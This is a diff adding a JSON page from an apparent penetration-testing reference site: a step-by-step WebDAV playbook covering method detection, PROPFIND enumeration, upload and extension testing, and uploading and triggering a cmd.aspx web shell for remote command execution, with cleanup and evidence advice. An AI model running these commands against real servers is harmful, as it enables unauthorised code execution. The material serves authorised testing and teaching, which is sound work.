@@ -1,0 +1,342 @@
+{
+ "slug": "webdav",
+ "title": "WebDAV — Complete Command Reference",
+ "navTitle": "",
+ "icon": "🗂️",
+ "sector": "network",
+ "group": "network",
+ "groupLabel": "Network Services",
+ "kind": "service",
+ "order": 190,
+ "reviewed": "2026-12-11",
+ "tags": [
+  "webdav"
+ ],
+ "description": "WebDAV turns an HTTP server into a writable file share. When IIS or Apache enables it without restricting methods, an authenticated or anonymous client can `PUT` files into the web root and then request them — which is what turns \"file upload\" into code execution. Confirm the extension mapping before you spend time on a payload.",
+ "intro": [],
+ "sections": [
+  {
+   "id": "webdav-detect-webdav",
+   "title": "Detect WebDAV",
+   "rawTitle": "Detect WebDAV",
+   "blocks": [
+    {
+     "type": "step",
+     "id": "webdav-01",
+     "n": "01",
+     "title": "Confirm the DAV methods",
+     "priority": "Core",
+     "priorityRaw": "Core",
+     "runOn": "kali",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "nmap -p <TARGET_PORT> --script http-webdav-scan <TARGET_IP>\ncurl -sS -i -X OPTIONS \"http://<TARGET_IP>:<TARGET_PORT>/\" | grep -iE \"^(Allow|DAV|Server):\"\ncurl -sS -i -X OPTIONS \"http://<TARGET_IP>:<TARGET_PORT>/<SUBDIR>\" | grep -iE \"^(Allow|DAV):\""
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "`DAV: 1,2` and an `Allow` list containing `PUT`, `MOVE`, `COPY`, `MKCOL`, `PROPFIND` or `DELETE`.",
+      "decision": "`PUT` or `MOVE` allowed → Step 02. Only `PROPFIND`/`OPTIONS` → read-only DAV; use it for file discovery rather than upload. No DAV headers → this is plain HTTP; move to the upload page instead.",
+      "next": "Step 02.",
+      "mistake": "assuming `OPTIONS` lists every method. Some servers restrict methods per path; repeat the check on each directory you care about.",
+      "evidence": "the `OPTIONS` response with the `Allow` and `DAV` headers."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "webdav",
+     "tags": [
+      "webdav"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "webdav-02",
+     "n": "02",
+     "title": "Enumerate the collection",
+     "priority": "Core",
+     "priorityRaw": "Core",
+     "runOn": "kali",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "curl -sS -X PROPFIND -H \"Depth: 1\" \"http://<TARGET_IP>:<TARGET_PORT>/\" | head -80\ncadaver \"http://<TARGET_IP>:<TARGET_PORT>/\""
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "file names, timestamps, authors and directories returned by `PROPFIND`, and a `cadaver` prompt that accepts `ls`.",
+      "decision": "writable directories and interesting files → Step 03. Authentication prompt → try the credentials you already hold before treating it as locked.",
+      "next": "Step 03.",
+      "mistake": "using a browser for `PROPFIND`. Browsers send `GET`; the listing only appears with an explicit `PROPFIND` and a `Depth` header.",
+      "evidence": "the `PROPFIND` listing and any credentials that worked."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "webdav",
+     "tags": [
+      "webdav"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "webdav-03",
+     "n": "03",
+     "title": "Test the upload path",
+     "priority": "Core",
+     "priorityRaw": "Core",
+     "runOn": "kali",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "davtest -url \"http://<TARGET_IP>:<TARGET_PORT>/\" -auth '<USERNAME>:<PASSWORD>'"
+      },
+      {
+       "lang": "bash",
+       "code": "curl -sS -X PUT \"http://<TARGET_IP>:<TARGET_PORT>/canary-<RANDOM>.txt\" --data-binary \"webdav-canary\"\ncurl -sS \"http://<TARGET_IP>:<TARGET_PORT>/canary-<RANDOM>.txt\""
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "`SUCCEED` lines from `davtest`, a `201 Created` on `PUT`, and the canary content on `GET`.",
+      "decision": "plain text uploads and reads back → find which extensions execute (Step 04). Upload is blocked → try `MOVE`/`COPY` (Step 05) or stop and use the application's own upload feature.",
+      "next": "Step 04.",
+      "mistake": "uploading a shell before confirming that a harmless file survives. If the server rewrites or quarantines uploads, no payload will work.",
+      "evidence": "the `PUT` status, the `GET` response, and the stored path."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "webdav",
+     "tags": [
+      "webdav"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "webdav-04",
+     "n": "04",
+     "title": "Find the executed extension",
+     "priority": "Conditional",
+     "priorityRaw": "Conditional",
+     "runOn": "kali",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "for ext in asp aspx php jsp phtml ashx asmx cer; do\n  curl -sS -o /dev/null -w \"$ext %{http_code}\\n\" -X PUT \\\n    \"http://<TARGET_IP>:<TARGET_PORT>/probe-<RANDOM>.$ext\" --data-binary \"probe\"\ndone"
+      },
+      {
+       "lang": "bash",
+       "code": "curl -sS -i \"http://<TARGET_IP>:<TARGET_PORT>/probe-<RANDOM>.aspx\" | head -20"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "a `201` on upload and a response that runs the file rather than serving it as text (an error page from the runtime is a good sign).",
+      "decision": "an extension executes → Step 05. All extensions return the source as text → the server maps no handler in that directory, or an `.htaccess`/`web.config` is required.",
+      "next": "Step 05.",
+      "mistake": "assuming IIS means `.aspx` works everywhere. Request filtering and handler mappings are per-site; test rather than guess.",
+      "evidence": "the extension matrix with status codes, and the response that proves execution."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "webdav",
+     "tags": [
+      "webdav"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "webdav-05",
+     "n": "05",
+     "title": "Upload and trigger a payload",
+     "priority": "Conditional",
+     "priorityRaw": "Conditional",
+     "runOn": "kali",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "curl -sS -X PUT \"http://<TARGET_IP>:<TARGET_PORT>/cmd.aspx\" --data-binary @cmd.aspx\ncurl -sS \"http://<TARGET_IP>:<TARGET_PORT>/cmd.aspx?cmd=whoami\""
+      },
+      {
+       "lang": "bash",
+       "code": "# when PUT is filtered, try COPY/MOVE into an executable directory\ncurl -sS -X MOVE \"http://<TARGET_IP>:<TARGET_PORT>/upload.txt\" \\\n  -H \"Destination: http://<TARGET_IP>:<TARGET_PORT>/cmd.aspx\""
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "command output from the requested URL, or a runtime error that shows the handler loaded your file.",
+      "decision": "output returns → RCE; capture it and clean up the file. The handler rejects the payload → request filtering is blocking tokens; use a minimal file and encode the parameter names.",
+      "next": "evidence capture and cleanup.",
+      "mistake": "leaving the shell on the target. Delete it with `DELETE` (or `cadaver rm`) and record that you did.",
+      "evidence": "the upload request, the URL that executed, the command output and the deletion."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "webdav",
+     "tags": [
+      "webdav"
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "webdav-decision-tree",
+   "title": "Decision tree",
+   "rawTitle": "Decision tree",
+   "blocks": [
+    {
+     "type": "table",
+     "headers": [
+      "Finding",
+      "Do this",
+      "Do not"
+     ],
+     "rows": [
+      [
+       "`PUT` allowed anonymously",
+       "Upload canary (Step 03)",
+       "Assume execution"
+      ],
+      [
+       "`DAV` but no `PUT`",
+       "`PROPFIND` enumeration (Step 02)",
+       "Force an upload"
+      ],
+      [
+       "Auth prompt",
+       "Try known credentials",
+       "Brute force first"
+      ],
+      [
+       "Text uploads work",
+       "Extension matrix (Step 04)",
+       "Upload a full shell blind"
+      ],
+      [
+       "`PUT` blocked, `MOVE` allowed",
+       "Move into web root (Step 05)",
+       "Give up"
+      ],
+      [
+       "No handler executes",
+       "Look for `.config`/`.htaccess` write",
+       "Claim RCE from an uploaded file"
+      ]
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "webdav-troubleshooting",
+   "title": "Troubleshooting",
+   "rawTitle": "Troubleshooting",
+   "blocks": [
+    {
+     "type": "table",
+     "headers": [
+      "Symptom",
+      "Cause",
+      "Fix"
+     ],
+     "rows": [
+      [
+       "`405 Method Not Allowed`",
+       "DAV disabled or method blocked",
+       "Re-check `OPTIONS`; try another path"
+      ],
+      [
+       "`401` on `PUT`",
+       "Auth required",
+       "Use the credentials you hold"
+      ],
+      [
+       "`403` after upload",
+       "Request filtering",
+       "Try a different extension or a benign payload"
+      ],
+      [
+       "File returns as text",
+       "No handler mapped",
+       "Use an executable directory"
+      ],
+      [
+       "`PROPFIND` returns empty",
+       "Wrong `Depth` or path",
+       "Set `Depth: 1`, try the site root"
+      ],
+      [
+       "Shell deleted immediately",
+       "Antivirus on the web root",
+       "Use a different path or stop"
+      ]
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "webdav-evidence",
+   "title": "Evidence",
+   "rawTitle": "Evidence",
+   "blocks": [
+    {
+     "type": "ul",
+     "items": [
+      "The `OPTIONS` response proving DAV and the allowed methods.",
+      "The upload request, status code and storage path.",
+      "The extension that executed and the command output.",
+      "The deletion of every file you uploaded."
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "webdav-references",
+   "title": "References",
+   "rawTitle": "References",
+   "blocks": [
+    {
+     "type": "ul",
+     "items": [
+      "`man curl`, `nmap --script-help http-webdav-scan`, `davtest -h`.",
+      "OWASP WSTG — testing for WebDAV:",
+      "Microsoft: WebDAV and request filtering on IIS."
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "webdav-verification-note",
+   "title": "Verification note",
+   "rawTitle": "Verification note",
+   "blocks": [
+    {
+     "type": "p",
+     "text": "Commands were adapted from the private lotus-vault field notes and checked against the locally installed `curl`, `nmap` and `davtest` help output. No target was contacted, so every step is **Documented**. Method permissions and handler mappings are environment dependent; Steps 04–05 are **Conditional** and only run on an authorised lab."
+    }
+   ],
+   "tables": []
+  }
+ ],
+ "stepCount": 5,
+ "commandCount": 8
+}
